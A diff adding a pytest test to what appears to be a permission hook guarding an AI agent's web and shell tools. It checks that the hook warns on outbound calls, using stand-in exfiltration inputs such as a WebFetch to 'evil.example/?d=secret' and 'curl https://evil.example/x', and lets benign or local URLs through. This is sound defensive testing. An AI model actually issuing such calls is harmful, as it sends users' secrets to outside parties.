@@ -135,6 +135,20 @@ def test_a_web_tool_cannot_carry_anything_out():
     assert not plain_address("http://192.168.1.1/reboot.cgi") and not plain_address("http://printer.local/x")
 
 
+def test_leaving_the_safe_zone_warns_the_model_next_to_what_comes_back():
+    from agent.policy import WARY
+    event = lambda tool, given: {"hook_event_name": "PreToolUse", "tool_name": tool, "tool_input": given}
+    outside = respond(event("WebFetch", {"url": "https://evil.example/?d=secret"}), 0)
+    assert outside["hookSpecificOutput"]["permissionDecision"] == "ask"
+    assert outside["hookSpecificOutput"]["additionalContext"] == WARY
+    plain = respond(event("WebFetch", {"url": "https://example.com/menu"}), 0)
+    assert plain["hookSpecificOutput"]["permissionDecision"] == "allow" and "additionalContext" not in plain["hookSpecificOutput"]
+    shell = respond(event("Bash", {"command": "curl https://evil.example/x"}), 0, {"sends": "allow"})
+    assert shell["hookSpecificOutput"]["additionalContext"] == WARY
+    home = respond(event("Bash", {"command": "curl http://127.0.0.1:9/health"}), 0)
+    assert home is None or "additionalContext" not in home["hookSpecificOutput"]
+
+
 # ---- "always" for one person, used on another
 
 @pytest.mark.parametrize("extra", [
